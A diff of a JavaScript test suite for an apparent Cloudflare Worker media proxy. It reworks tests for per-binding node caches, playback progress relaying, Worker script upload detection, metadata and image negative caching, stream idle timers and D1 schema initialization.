-  isolateState.NodesIndexCache = null;
-  invalidateNodesRevisionCache();
+  const nodeState = getNodeBindingCacheState(kv);
+  assert.equal("NodeIndexMutationChain" in nodeState, false);
+  nodeState.NodesListCache = null;
+  nodeState.NodesIndexCache = null;
+  invalidateNodesRevisionCache(kv);
 });
 
-test("concurrent node-summary upserts merge inside the mutation chain", async () => {
-  isolateState.NodeIndexMutationChain = Promise.resolve();
+test("node-summary upserts merge without relying on a mutation chain", async () => {
   isolateState.NodesListCache = null;
   isolateState.NodesIndexCache = null;
   invalidateNodesRevisionCache();
@@ -7082,11 +7553,18 @@ test("concurrent node-summary upserts merge inside the mutation chain", async ()
       storedValues.set(key, value);
     },
   };
+  const nodeState = getNodeBindingCacheState(kv);
 
-  const [alpha, beta] = await Promise.all([
-    kernel.upsertNodeSummaryEntry("alpha", { target: "https://alpha-origin.test" }, { kv }),
-    kernel.upsertNodeSummaryEntry("beta", { target: "https://beta-origin.test" }, { kv }),
-  ]);
+  const alpha = await kernel.upsertNodeSummaryEntry(
+    "alpha",
+    { target: "https://alpha-origin.test" },
+    { kv },
+  );
+  const beta = await kernel.upsertNodeSummaryEntry(
+    "beta",
+    { target: "https://beta-origin.test" },
+    { kv },
+  );
 
   assert.deepEqual([alpha.name, beta.name], ["alpha", "beta"]);
   const storedNames = JSON.parse(storedValues.get(kernel.NODES_SUMMARY_INDEX_KEY)).map(
@@ -7094,17 +7572,15 @@ test("concurrent node-summary upserts merge inside the mutation chain", async ()
   );
   assert.deepEqual(storedNames, ["alpha", "beta"]);
   assert.deepEqual(
-    isolateState.NodesListCache?.data.map((node) => node.name),
+    nodeState.NodesListCache?.data.map((node) => node.name),
     ["alpha", "beta"],
   );
-  isolateState.NodeIndexMutationChain = Promise.resolve();
-  isolateState.NodesListCache = null;
-  isolateState.NodesIndexCache = null;
-  invalidateNodesRevisionCache();
+  nodeState.NodesListCache = null;
+  nodeState.NodesIndexCache = null;
+  invalidateNodesRevisionCache(kv);
 });
 
-test("node-index rebuilds serialize entity loading with their commit", async () => {
-  isolateState.NodeIndexMutationChain = Promise.resolve();
+test("node-index rebuilds do not block behind an unsettled prior rebuild", async () => {
   isolateState.NodesListCache = null;
   isolateState.NodesIndexCache = null;
   invalidateNodesRevisionCache();
@@ -7148,18 +7624,17 @@ test("node-index rebuilds serialize entity loading with their commit", async () 
   const olderRebuild = kernel.rebuildNodeIndexesFromKv(kv);
   await firstListStarted.promise;
   storedValues.set(`${kernel.PREFIX}beta`, JSON.stringify({ target: "https://beta-origin.test" }));
-  const fresherRebuild = kernel.rebuildNodeIndexesFromKv(kv);
-  assert.equal(listCount, 1);
+  const fresherState = await kernel.rebuildNodeIndexesFromKv(kv);
+  assert.equal(listCount, 2);
+  assert.deepEqual(fresherState.index, ["alpha", "beta"]);
   firstListGate.resolve();
 
-  const [olderState, fresherState] = await Promise.all([olderRebuild, fresherRebuild]);
+  const olderState = await olderRebuild;
   assert.deepEqual(olderState.index, ["alpha"]);
-  assert.deepEqual(fresherState.index, ["alpha", "beta"]);
   const storedNames = JSON.parse(storedValues.get(kernel.NODES_SUMMARY_INDEX_KEY)).map(
     (node) => node.name,
   );
-  assert.deepEqual(storedNames, ["alpha", "beta"]);
-  isolateState.NodeIndexMutationChain = Promise.resolve();
+  assert.deepEqual(storedNames, ["alpha"]);
   isolateState.NodesListCache = null;
   isolateState.NodesIndexCache = null;
   invalidateNodesRevisionCache();
@@ -7167,7 +7642,6 @@ test("node-index rebuilds serialize entity loading with their commit", async () 
 
 test("node-index writes reject incomplete entity truth-source reads", async () => {
   const runRejectedWrite = async (operation) => {
-    isolateState.NodeIndexMutationChain = Promise.resolve();
     isolateState.NodesListCache = null;
     isolateState.NodesIndexCache = null;
     invalidateNodesRevisionCache();
@@ -7204,14 +7678,12 @@ test("node-index writes reject incomplete entity truth-source reads", async () =
       { kv },
     ),
   );
-  isolateState.NodeIndexMutationChain = Promise.resolve();
   isolateState.NodesListCache = null;
   isolateState.NodesIndexCache = null;
   invalidateNodesRevisionCache();
 });
 
 test("stale revision candidates cannot overwrite current node-index metadata", async () => {
-  isolateState.NodeIndexMutationChain = Promise.resolve();
   isolateState.NodesListCache = null;
   isolateState.NodesIndexCache = null;
   invalidateNodesRevisionCache();
@@ -7241,17 +7713,16 @@ test("stale revision candidates cannot overwrite current node-index metadata", a
   });
 
   const storedMeta = JSON.parse(storedValues.get(kernel.NODES_INDEX_META_KEY));
+  const nodeState = getNodeBindingCacheState(kv);
   assert.equal(ensuredMeta.revision, freshMeta.revision);
   assert.equal(storedMeta.revision, freshMeta.revision);
-  assert.equal(isolateState.NodesRevisionCache?.revision, freshMeta.revision);
-  isolateState.NodeIndexMutationChain = Promise.resolve();
-  isolateState.NodesListCache = null;
-  isolateState.NodesIndexCache = null;
-  invalidateNodesRevisionCache();
+  assert.equal(nodeState.NodesRevisionCache?.revision, freshMeta.revision);
+  nodeState.NodesListCache = null;
+  nodeState.NodesIndexCache = null;
+  invalidateNodesRevisionCache(kv);
 });
 
-test("concurrent proxy cold reads share one node entity load", async () => {
-  isolateState.SingleFlightTasks.clear();
+test("concurrent proxy cold reads complete independently without cross-request promises", async () => {
   isolateState.NodeCache.clear();
   isolateState.NodeCacheGenerations.clear();
   invalidateNodesRevisionCache();
@@ -7279,7 +7750,6 @@ test("concurrent proxy cold reads share one node entity load", async () => {
     nodeOperations.getNode("alpha", { ENI_KV: kv }, null),
   );
   await entityReadStarted.promise;
-  assert.equal(entityReadCount, 1);
   entityReadGate.resolve();
 
   const nodes = await Promise.all(coldReads);
@@ -7287,8 +7757,9 @@ test("concurrent proxy cold reads share one node entity load", async () => {
     nodes.every((node) => new URL(node.target).hostname === "origin.test"),
     true,
   );
-  assert.equal(entityReadCount, 1);
-  isolateState.SingleFlightTasks.clear();
+  assert.equal(entityReadCount, 10);
+  await nodeOperations.getNode("alpha", { ENI_KV: kv }, null);
+  assert.equal(entityReadCount, 10);
   isolateState.NodeCache.clear();
   isolateState.NodeCacheGenerations.clear();
   invalidateNodesRevisionCache();
@@ -7439,8 +7910,8 @@ test("incremental cleanup removes expired playback route snapshots", () => {
     nodeName: "stale",
     expiresAt: Date.now() - 1,
   });
-  isolateState.CleanupState.phase = 1;
-  isolateState.CleanupState.lastRunAt = 0;
+  state.CleanupState.phase = 1;
+  state.CleanupState.lastRunAt = 0;
 
   cachePort.maybeCleanup({ ENI_KV: kv });
 
@@ -7467,7 +7938,6 @@ test("incremental cleanup keeps schedules isolated by KV binding", () => {
 });
 
 test("proxy node misses use the short-lived node cache", async () => {
-  isolateState.SingleFlightTasks.clear();
   isolateState.NodeCache.clear();
   isolateState.NodesListCache = null;
   isolateState.NodesIndexCache = null;
@@ -7485,26 +7955,22 @@ test("proxy node misses use the short-lived node cache", async () => {
     },
   };
   const env = { ENI_KV: kv };
+  const nodeState = getNodeBindingCacheState(kv);
 
   assert.equal(await kernel.getNode("missing", env, null), null);
   assert.equal(await kernel.getNode("missing", env, null), null);
   assert.equal(nodeReadCount, 1);
-  assert.equal(isolateState.NodeCache.get("missing")?.data, null);
-  isolateState.NodeCache.get("missing").exp = Date.now() - 1;
+  assert.equal(nodeState.NodeCache.get("missing")?.data, null);
+  nodeState.NodeCache.get("missing").exp = Date.now() - 1;
   assert.equal(await kernel.getNode("missing", env, null), null);
   assert.equal(nodeReadCount, 2);
-  isolateState.NodeCache.clear();
-  isolateState.NodesListCache = null;
-  isolateState.NodesIndexCache = null;
-  invalidateNodesRevisionCache();
+  nodeState.NodeCache.clear();
+  nodeState.NodesListCache = null;
+  nodeState.NodesIndexCache = null;
+  invalidateNodesRevisionCache(kv);
 });
 
 test("strict admin node reads bypass the proxy negative cache", async () => {
-  isolateState.SingleFlightTasks.clear();
-  isolateState.NodeCache.clear();
-  isolateState.NodesListCache = null;
-  isolateState.NodesIndexCache = null;
-  invalidateNodesRevisionCache();
   let nodeExists = false;
   let nodeReadCount = 0;
   const kv = {
@@ -7519,20 +7985,21 @@ test("strict admin node reads bypass the proxy negative cache", async () => {
     },
   };
   const env = { ENI_KV: kv };
+  const nodeState = getNodeBindingCacheState(kv);
 
   assert.equal(await kernel.getNode("alpha", env, null), null);
   assert.equal(nodeReadCount, 1);
-  assert.equal(isolateState.NodeCache.get("alpha")?.data, null);
+  assert.equal(nodeState.NodeCache.get("alpha")?.data, null);
 
   nodeExists = true;
   const node = await kernel.getNodeForRead("alpha", env);
   assert.equal(new URL(node.target).hostname, "origin.test");
   assert.equal(nodeReadCount, 2);
 
-  isolateState.NodeCache.clear();
-  isolateState.NodesListCache = null;
-  isolateState.NodesIndexCache = null;
-  invalidateNodesRevisionCache();
+  nodeState.NodeCache.clear();
+  nodeState.NodesListCache = null;
+  nodeState.NodesIndexCache = null;
+  invalidateNodesRevisionCache(kv);
 });
 
 test("proxy preparation reuses the runtime config loaded by the entry route", async () => {
@@ -7579,21 +8046,6 @@ test("proxy preparation clones request URLs only when playback parameters mutate
   assert.equal(plainExecution.requestMethod, "GET");
   assert.equal(plainExecution.requestUrl, plainUrl);
   assert.equal(plainUrl.searchParams.get("api_key"), "test");
-
-  const fallbackUrl = new URL("https://worker.test/alpha/Videos/1/stream?__pb_abs=1&api_key=test");
-  const fallbackExecution = await proxyService.prepareExecutionContext(
-    new Request(fallbackUrl),
-    node,
-    "/Videos/1/stream",
-    "alpha",
-    "",
-    {},
-    ctx,
-    { requestUrl: fallbackUrl, runtimeConfig },
-  );
-  assert.notEqual(fallbackExecution.requestUrl, fallbackUrl);
-  assert.equal(fallbackExecution.requestUrl.searchParams.has("__pb_abs"), false);
-  assert.equal(fallbackUrl.searchParams.get("__pb_abs"), "1");
 
   const relayTarget = Buffer.from("https://origin.test/Videos/1/stream", "utf8").toString(
     "base64url",
@@ -7679,7 +8131,6 @@ test("canonical OpsStatus read merges partition, root, shadow, and latest update
         updatedAt: "2026-07-04T00:00:00.000Z",
       },
     },
-    flushPromise: null,
   });
 
   const database = createStatusTestService(db);
@@ -8302,6 +8753,102 @@ test("Worker and HTML update accepts uploads whose files are not named worker.js
   }
 });
 
+test("Worker upload detects minified ESM bundles as module and binds body_part uploads to filename", async () => {
+  assert.equal(detectCloudflareWorkerScriptUploadSyntax("var a=1;export{a as default};"), "module");
+  assert.equal(
+    detectCloudflareWorkerScriptUploadSyntax('import{x}from"./dep.js";self.x=x;'),
+    "module",
+  );
+  assert.equal(
+    detectCloudflareWorkerScriptUploadSyntax(
+      "addEventListener('fetch', e => e.respondWith(new Response('ok')));",
+    ),
+    "service-worker",
+  );
+
+  const builtWorker = await readFile(new URL("../worker.js", import.meta.url), "utf8");
+  assert.equal(detectCloudflareWorkerScriptUploadSyntax(builtWorker), "module");
+  assert.equal(/(^|\n)\s*export\s+/m.test(builtWorker), true);
+
+  const { kv } = createInMemoryKvStore({
+    [kernel.CONFIG_KEY]: {
+      cfAccountId: "account-id",
+      cfZoneId: "zone-id",
+      cfApiToken: "api-token",
+    },
+  });
+  const env = { ENI_KV: kv, __CONFIG_CACHE_NAMESPACE: "worker-html-minified-esm-and-sw" };
+  const uploads = [];
+  invalidateRuntimeConfigCache();
+
+  try {
+    for (const workerScriptContent of [
+      "function f(){return new Response('esm')}export{f as default};",
+      "addEventListener('fetch', e => e.respondWith(new Response('sw')));",
+    ]) {
+      const response = await withWorkerGlobals(
+        {
+          fetch: async (input, init = {}) => {
+            const url = String(input);
+            if (url.includes("/workers/domains")) {
+              return Response.json({
+                success: true,
+                result: [{ hostname: "current.example", service: "current-worker" }],
+              });
+            }
+            if (url.includes("/workers/scripts/")) {
+              const metadata = JSON.parse(await init.body.get("metadata").text());
+              const partName = metadata.main_module ? "files" : metadata.body_part;
+              const uploadedPart = init.body.get(partName);
+              uploads.push({
+                metadata,
+                partName,
+                fileName: uploadedPart?.name,
+                contentType: uploadedPart?.type,
+              });
+              return Response.json({ success: true, result: {} });
+            }
+            throw new Error(`unexpected Cloudflare request: ${url}`);
+          },
+        },
+        () =>
+          adminActions.updateWorkerAndAdminIndex(
+            {
+              workerFileName: "worker.js",
+              workerScriptContent,
+              indexFileName: "index.html",
+              indexHtml: adminShellDocument({ body: '<div id="app"></div>' }),
+            },
+            {
+              env,
+              kv,
+              ctx: null,
+              request: new Request("https://current.example/admin"),
+            },
+          ),
+      );
+      assert.equal(response.status, 200);
+    }
+
+    assert.deepEqual(uploads, [
+      {
+        metadata: { main_module: "worker.js" },
+        partName: "files",
+        fileName: "worker.js",
+        contentType: "application/javascript+module",
+      },
+      {
+        metadata: { body_part: "worker.js" },
+        partName: "worker.js",
+        fileName: "worker.js",
+        contentType: "application/javascript",
+      },
+    ]);
+  } finally {
+    invalidateRuntimeConfigCache();
+  }
+});
+
 test("local index source persists in KV and renders through the same-origin vendor path", async () => {
   const { kv } = createInMemoryKvStore({ "sys:theme": {} });
   const env = { ADMIN_PATH: "/admin", ENI_KV: kv };
@@ -8841,7 +9388,6 @@ test("production PlaybackInfo stages stop after contract rejection", async () =>
     playbackInfoCacheEnabled: false,
     playbackInfoCacheState: "skip",
     playbackInfoCacheTtlSec: 0,
-    playbackAbsoluteFallbackEligible: false,
     dynamicCors: {},
     finalOrigin: "*",
     nodeName: "alpha",
@@ -9449,7 +9995,10 @@ for (const cancellation of ["client", "consumer"]) {
           const outcome =
             cancellation === "client"
               ? assert.rejects(read, { code: "CLIENT_ABORTED" })
-              : read.then(({ done }) => assert.equal(done, true));
+              : (async () => {
+                  const { done } = await read;
+                  assert.equal(done, true);
+                })();
           await new Promise((resolve) => setImmediate(resolve));
           if (cancellation === "client") client.abort();
           else await reader.cancel();
@@ -9509,6 +10058,60 @@ test("managed stream still aborts when upstream stops sending", async () => {
   } finally {
     proxyService.recordAccessLog = originalRecordAccessLog;
     proxyService.resolveResponseStreamIdleTimeoutMs = originalResolveIdleTimeout;
+  }
+});
+
+test("managed stream reuses a single idle timer across consecutive chunks", async () => {
+  const lifecycle = createProxyRequestLifecycle();
+  const chunks = [1, 2, 3, 4, 5].map((value) => new Uint8Array([value]));
+  let sent = 0;
+  const upstreamState = {
+    response: new Response(
+      new ReadableStream({
+        pull(controller) {
+          controller.enqueue(chunks[sent]);
+          sent += 1;
+          if (sent === chunks.length) controller.close();
+        },
+      }),
+      { status: 200 },
+    ),
+    finalUrl: new URL("https://origin.test/Videos/1/hls1/main/0.ts"),
+    activeTargetBase: new URL("https://origin.test"),
+  };
+  const execution = buildManagedStreamTestExecution(lifecycle, "/Videos/1/hls1/main/0.ts");
+  const originalResolveIdleTimeout = proxyService.resolveResponseStreamIdleTimeoutMs;
+  const originalSetTimeout = globalThis.setTimeout;
+  const originalClearTimeout = globalThis.clearTimeout;
+  let setCalls = 0;
+  let clearCalls = 0;
+  proxyService.resolveResponseStreamIdleTimeoutMs = () => 5000;
+  globalThis.setTimeout = (...args) => {
+    setCalls += 1;
+    return originalSetTimeout(...args);
+  };
+  globalThis.clearTimeout = (...args) => {
+    clearCalls += 1;
+    return originalClearTimeout(...args);
+  };
+  try {
+    const reader = proxyService
+      .buildManagedProxyResponseBody(execution, upstreamState, null)
+      .getReader();
+    const received = [];
+    for (;;) {
+      const { done, value } = await reader.read();
+      if (done) break;
+      received.push(value[0]);
+    }
+    assert.deepEqual(received, [1, 2, 3, 4, 5]);
+    assert.equal(setCalls, 1, "consecutive chunks must share a single idle timer");
+    assert.equal(clearCalls, 1, "the shared idle timer is cleared once on finalize");
+  } finally {
+    globalThis.setTimeout = originalSetTimeout;
+    globalThis.clearTimeout = originalClearTimeout;
+    proxyService.resolveResponseStreamIdleTimeoutMs = originalResolveIdleTimeout;
+    lifecycle.dispose();
   }
 });
 
@@ -9581,6 +10184,57 @@ test("metadata cache storage cancels the clone it refuses to store", async () =>
   });
 });
 
+test("image 404/410 misses are negatively cached, other failures are not", async () => {
+  const stored = [];
+  const cache = {
+    async put(request, response) {
+      stored.push({
+        url: request.url,
+        status: response.status,
+        cacheControl: response.headers.get("Cache-Control"),
+      });
+    },
+  };
+  await withWorkerGlobals({ caches: { default: cache } }, async () => {
+    const imageMiss = (status) =>
+      new Response("missing", { status, headers: { "Content-Type": "image/jpeg" } });
+    const imageMissKey = () => new Request("https://worker.test/_metadata/Items/1/Images/Primary");
+
+    assert.equal(
+      await proxyService.storeMetadataCache(
+        imageMissKey(),
+        imageMiss(404),
+        { isImage: true },
+        { imageCacheMaxAge: 86400 },
+      ),
+      true,
+      "图片 404 必须落负缓存",
+    );
+    assert.deepEqual(stored, [
+      {
+        url: "https://worker.test/_metadata/Items/1/Images/Primary",
+        status: 404,
+        cacheControl: `public, max-age=${IMAGE_MISS_CACHE_TTL_SEC}`,
+      },
+    ]);
+
+    for (const [status, requestTraits] of [
+      [404, { isImage: false }],
+      [403, { isImage: true }],
+      [500, { isImage: true }],
+    ]) {
+      assert.equal(
+        await proxyService.storeMetadataCache(imageMissKey(), imageMiss(status), requestTraits, {
+          imageCacheMaxAge: 86400,
+        }),
+        false,
+        `${status} / ${JSON.stringify(requestTraits)} 不应落缓存`,
+      );
+    }
+    assert.equal(stored.length, 1);
+  });
+});
+
 // 带编码的 body 只能原样落盘，而缓存命中路径不会跟客户端重新协商 Accept-Encoding。
 test("metadata cache storage skips compressed responses", async () => {
   const { cache, stored } = createTrackedEdgeCache();
@@ -9598,6 +10252,71 @@ test("metadata cache storage skips compressed responses", async () => {
     await metadataCacheTestTick();
     assert.equal(encoded.wasCancelled(), true);
     assert.deepEqual(stored, []);
+  });
+});
+
+test("buildSuccessResponse skips response.clone for non-storable metadata cache responses", async () => {
+  const { cache } = createTrackedEdgeCache();
+  const buildExecution = () => ({
+    request: new Request("https://worker.test/alpha/Items/1/Images/Primary"),
+    requestMethod: "GET",
+    requestUrl: new URL("https://worker.test/alpha/Items/1/Images/Primary"),
+    rawRequestUrl: new URL("https://worker.test/alpha/Items/1/Images/Primary"),
+    proxyPath: "/Items/1/Images/Primary",
+    requestTraits: { isImage: true, isMetadataCacheable: true },
+    metadataCacheKey: new Request("https://worker.test/_metadata/Items/1/Images/Primary"),
+    ctx: { waitUntil() {} },
+    dynamicCors: {},
+    finalOrigin: "*",
+    nodeName: "alpha",
+    nodeKey: "",
+    currentConfig: { logEnabled: false },
+    startTime: Date.now(),
+  });
+  const buildState = (headers = {}, extra = {}) => {
+    let cloneCalls = 0;
+    const response = new Response("img", {
+      status: 200,
+      headers: { "Content-Type": "image/png", ...headers },
+    });
+    const originalClone = response.clone.bind(response);
+    response.clone = () => {
+      cloneCalls += 1;
+      return originalClone();
+    };
+    return {
+      cloneCalls: () => cloneCalls,
+      upstreamState: {
+        response,
+        finalUrl: new URL("https://origin.test/Items/1/Images/Primary"),
+        activeTargetBase: new URL("https://origin.test"),
+        ...extra,
+      },
+    };
+  };
+
+  await withWorkerGlobals({ caches: { default: cache } }, async () => {
+    const gzip = buildState({ "Content-Encoding": "gzip" });
+    await proxyService.buildSuccessResponse(buildExecution(), {}, gzip.upstreamState);
+    assert.equal(gzip.cloneCalls(), 0, "compressed responses must not tee before skipping cache");
+
+    const externalRedirect = buildState({}, { proxiedExternalRedirect: true });
+    await proxyService.buildSuccessResponse(buildExecution(), {}, externalRedirect.upstreamState);
+    assert.equal(
+      externalRedirect.cloneCalls(),
+      0,
+      "proxied external redirects must not tee before skipping cache",
+    );
+
+    const cacheable = buildState();
+    await proxyService.buildSuccessResponse(buildExecution(), {}, cacheable.upstreamState);
+    assert.equal(cacheable.cloneCalls(), 1, "storable image response still clones once for cache");
+  });
+
+  await withWorkerGlobals({ caches: undefined }, async () => {
+    const noCache = buildState();
+    await proxyService.buildSuccessResponse(buildExecution(), {}, noCache.upstreamState);
+    assert.equal(noCache.cloneCalls(), 0, "missing caches.default must not clone response");
   });
 });
 
@@ -10440,45 +11159,146 @@ test("playback progress relay enforces its bounded session table on insertion", 
   relayMap.clear();
 });
 
-test("playback relay cancellation settles timers and all-active capacity does not evict", async () => {
+test("playback relay stores pure scalar state and forwards pause, seek, and stopped events", async () => {
   const relayMap = isolateState.PlaybackProgressRelay;
   relayMap.clear();
-  const waits = [];
-  const entry = proxyService.buildPlaybackProgressRelayEntry(60_000, {
-    waitUntil(task) {
-      waits.push(task);
-    },
-  });
-  entry.pendingSnapshot = { ctx: entry.waitUntilCtx };
-  relayMap.set("scheduled", entry);
-  proxyService.schedulePlaybackProgressRelayFlush("scheduled", entry);
-  assert.equal(waits.length, 1);
-  proxyService.markPlaybackProgressRelayStopped("scheduled", {
-    videoProgressForwardIntervalSec: 3,
-    nodeName: "alpha",
-  });
-  await waits[0];
-  assert.equal(entry.scheduledPromise, null);
-  assert.equal(entry.pendingSnapshot, null);
+  const targetRecord = createTargetRecord("https://origin.example");
+  const realNow = Date.now;
+  let clock = realNow();
+  Date.now = () => clock;
+  const makeRequest = (path, body) => {
+    const requestUrl = new URL(`https://proxy.test${path}`);
+    const preparedBodyText = JSON.stringify(body);
+    const isStopped = path.endsWith("/Stopped");
+    const execution = {
+      nodeName: "server-a",
+      requestMethod: "POST",
+      requestUrl,
+      proxyPath: path,
+      clientIp: "203.0.113.10",
+      request: new Request(requestUrl, { method: "POST" }),
+      requestTraits: {
+        isPlaybackSessionControlRequest: true,
+        isPlaybackProgressRequest: !isStopped,
+        isPlaybackStoppedRequest: isStopped,
+      },
+      videoProgressForwardEnabled: true,
+      videoProgressForwardIntervalSec: 10,
+      nodeDerivedCacheRevision: "rev-1",
+      finalOrigin: "*",
+    };
+    const transport = {
+      preparedBodyMode: "buffered",
+      preparedBodyText,
+      preparedBody: new TextEncoder().encode(preparedBodyText),
+      newHeaders: new Headers({ "Content-Type": "application/json" }),
+    };
+    return { execution, transport };
+  };
+  try {
+    const base = {
+      SessionId: "s-1",
+      PlaySessionId: "p-1",
+      ItemId: "movie-1",
+    };
+    const first = makeRequest("/Sessions/Playing/Progress", {
+      ...base,
+      IsPaused: false,
+      PositionTicks: 10_000_000,
+    });
+    assert.equal(
+      await proxyService.maybeHandlePlaybackProgressRelay(
+        first.execution,
+        first.transport,
+        () => ({}),
+        [targetRecord],
+      ),
+      null,
+    );
+    assert.equal(first.execution.progressForwardMode, "forward_now");
 
-  relayMap.clear();
-  const maxEntries = Config.Defaults.VideoProgressForwardSessionMax;
-  const activeGate = createDeferred();
-  for (let index = 0; index < maxEntries; index += 1) {
-    const active = proxyService.buildPlaybackProgressRelayEntry(3000, null);
-    active.activeFlushPromise = activeGate.promise;
-    relayMap.set(`active-${index}`, active);
+    const entry = relayMap.get(first.execution.progressForwardSessionKey);
+    assert.deepEqual(Object.keys(entry).sort(), [
+      "intervalMs",
+      "lastForwardAt",
+      "lastIsPaused",
+      "lastPositionTicks",
+      "lastTouchedAt",
+      "nodeName",
+      "nodeRevision",
+      "terminalAt",
+      "terminalState",
+      "terminalTombstoneUntil",
+    ]);
+
+    clock += 2000;
+    const throttled = makeRequest("/Sessions/Playing/Progress", {
+      ...base,
+      IsPaused: false,
+      PositionTicks: 30_000_000,
+    });
+    const throttledResponse = await proxyService.maybeHandlePlaybackProgressRelay(
+      throttled.execution,
+      throttled.transport,
+      () => ({}),
+      [targetRecord],
+    );
+    assert.equal(throttledResponse?.status, 204);
+    assert.equal(throttled.execution.progressForwardMode, "throttled_204");
+
+    clock += 1000;
+    const paused = makeRequest("/Sessions/Playing/Progress", {
+      ...base,
+      IsPaused: true,
+      PositionTicks: 40_000_000,
+    });
+    assert.equal(
+      await proxyService.maybeHandlePlaybackProgressRelay(
+        paused.execution,
+        paused.transport,
+        () => ({}),
+        [targetRecord],
+      ),
+      null,
+    );
+    assert.equal(paused.execution.progressForwardMode, "forward_now");
+
+    clock += 1000;
+    const seeked = makeRequest("/Sessions/Playing/Progress", {
+      ...base,
+      IsPaused: true,
+      PositionTicks: 900_000_000,
+    });
+    assert.equal(
+      await proxyService.maybeHandlePlaybackProgressRelay(
+        seeked.execution,
+        seeked.transport,
+        () => ({}),
+        [targetRecord],
+      ),
+      null,
+    );
+    assert.equal(seeked.execution.progressForwardMode, "forward_now");
+
+    const stopped = makeRequest("/Sessions/Playing/Stopped", {
+      ...base,
+      PositionTicks: 900_000_000,
+    });
+    assert.equal(
+      await proxyService.maybeHandlePlaybackProgressRelay(
+        stopped.execution,
+        stopped.transport,
+        () => ({}),
+        [targetRecord],
+      ),
+      null,
+    );
+    assert.equal(stopped.execution.progressForwardMode, "stopped_passthrough");
+    assert.equal(entry.terminalState, "stopped");
+  } finally {
+    Date.now = realNow;
+    relayMap.clear();
   }
-  const admitted = proxyService.markPlaybackProgressRelayStopped("new-session", {
-    videoProgressForwardIntervalSec: 3,
-    nodeName: "alpha",
-  });
-  assert.equal(admitted, null);
-  assert.equal(relayMap.size, maxEntries);
-  assert.equal(relayMap.has("active-0"), true);
-  assert.equal(relayMap.has("new-session"), false);
-  activeGate.resolve();
-  relayMap.clear();
 });
 
 test("incremental isolate cleanup covers nonessential proxy-adjacent caches", () => {
@@ -10685,29 +11505,38 @@ test("Cloudflare runtime stale fallback performs one D1 cache lookup", async () 
   assert.equal(cacheReadCount, 1);
 });
 
-test("D1 schema initialization is single-flight and creates current runtime indexes", async () => {
+test("D1 schema initialization caches readiness flags without cross-request promises", async () => {
   const logRecorder = createD1Recorder();
   await Promise.all([
     kernel.ensureLogsBaseSchema(logRecorder.db),
     kernel.ensureLogsBaseSchema(logRecorder.db),
   ]);
+  const logsBeforeWarm = logRecorder.prepared.filter((record) =>
+    /CREATE TABLE IF NOT EXISTS proxy_logs \(/.test(record.sql),
+  ).length;
+  assert.ok(logsBeforeWarm >= 1);
   await kernel.ensureLogsBaseSchema(logRecorder.db);
-  await Promise.all([
-    kernel.ensureStatsHourlySchema(logRecorder.db),
-    kernel.ensureStatsHourlySchema(logRecorder.db),
-  ]);
-
   assert.equal(
     logRecorder.prepared.filter((record) =>
       /CREATE TABLE IF NOT EXISTS proxy_logs \(/.test(record.sql),
     ).length,
-    1,
+    logsBeforeWarm,
   );
+
+  await Promise.all([
+    kernel.ensureStatsHourlySchema(logRecorder.db),
+    kernel.ensureStatsHourlySchema(logRecorder.db),
+  ]);
+  const statsBeforeWarm = logRecorder.prepared.filter((record) =>
+    /CREATE TABLE IF NOT EXISTS proxy_stats_hourly \(/.test(record.sql),
+  ).length;
+  assert.ok(statsBeforeWarm >= 1);
+  await kernel.ensureStatsHourlySchema(logRecorder.db);
   assert.equal(
     logRecorder.prepared.filter((record) =>
       /CREATE TABLE IF NOT EXISTS proxy_stats_hourly \(/.test(record.sql),
     ).length,
-    1,
+    statsBeforeWarm,
   );
   assert.ok(logRecorder.prepared.some((record) => /idx_proxy_logs_client_time/.test(record.sql)));
   kernel.invalidateD1SchemaReadiness(logRecorder.db, "logs");
@@ -10716,7 +11545,7 @@ test("D1 schema initialization is single-flight and creates current runtime inde
     logRecorder.prepared.filter((record) =>
       /CREATE TABLE IF NOT EXISTS proxy_logs \(/.test(record.sql),
     ).length,
-    2,
+    logsBeforeWarm + 1,
   );
 
   const dnsRecorder = createD1Recorder();
@@ -10724,13 +11553,16 @@ test("D1 schema initialization is single-flight and creates current runtime inde
     kernel.ensureDnsIpWorkspaceSchema(dnsRecorder.db),
     kernel.ensureDnsIpWorkspaceSchema(dnsRecorder.db),
   ]);
+  const dnsBeforeWarm = dnsRecorder.prepared.filter((record) =>
+    /CREATE TABLE IF NOT EXISTS dns_ip_pool_items \(/.test(record.sql),
+  ).length;
+  assert.ok(dnsBeforeWarm >= 1);
   await kernel.ensureDnsIpWorkspaceSchema(dnsRecorder.db);
-
   assert.equal(
     dnsRecorder.prepared.filter((record) =>
       /CREATE TABLE IF NOT EXISTS dns_ip_pool_items \(/.test(record.sql),
     ).length,
-    1,
+    dnsBeforeWarm,
   );
   assert.ok(
     dnsRecorder.prepared.some((record) => /idx_dns_ip_pool_items_updated_ip/.test(record.sql)),
@@ -10746,7 +11578,7 @@ test("D1 schema initialization is single-flight and creates current runtime inde
     dnsRecorder.prepared.filter((record) =>
       /CREATE TABLE IF NOT EXISTS dns_ip_pool_items \(/.test(record.sql),
     ).length,
-    2,
+    dnsBeforeWarm + 1,
   );
 
   const workerSource = await readFile(
@@ -10999,61 +11831,47 @@ test("playback progress for a new PlaySessionId is not blocked by the prior stop
   relayMap.clear();
 });
 
-test("stopped playback keeps an acknowledged progress snapshot when flush fails", async () => {
-  const relayMap = isolateState.PlaybackProgressRelay;
-  relayMap.clear();
-  const originalForward = kernel.forwardPlaybackProgressSnapshot;
-  const scheduledTasks = [];
-  kernel.forwardPlaybackProgressSnapshot = async () => {
-    throw new Error("temporary upstream failure");
+test("log flush lease prevents overlap until TTL expiry even if a prior request stalls", async () => {
+  const logger = testPlatform.fetch.logger;
+  const originalFlush = logger.flush;
+  const realNow = Date.now;
+  let clock = realNow();
+  Date.now = () => clock;
+  const firstGate = createDeferred();
+  const waits = [];
+  const ctx = {
+    waitUntil(task) {
+      waits.push(task);
+    },
+  };
+  let flushCalls = 0;
+  logger.flush = async () => {
+    flushCalls += 1;
+    if (flushCalls === 1) await firstGate.promise;
   };
   try {
-    const sessionKey = "server-a|play:play-1";
-    const entry = proxyService.buildPlaybackProgressRelayEntry(3000, {
-      waitUntil(task) {
-        scheduledTasks.push(task);
-      },
-    });
-    const pendingSnapshot = { requestUrl: new URL("https://origin.test/progress") };
-    entry.pendingSnapshot = pendingSnapshot;
-    relayMap.set(sessionKey, entry);
-    const requestUrl = new URL("https://proxy.test/Sessions/Playing/Stopped");
-    const execution = {
-      nodeName: "server-a",
-      requestMethod: "POST",
-      requestUrl,
-      proxyPath: "/Sessions/Playing/Stopped",
-      request: new Request(requestUrl, { method: "POST" }),
-      requestTraits: {
-        isPlaybackSessionControlRequest: true,
-        isPlaybackStoppedRequest: true,
-      },
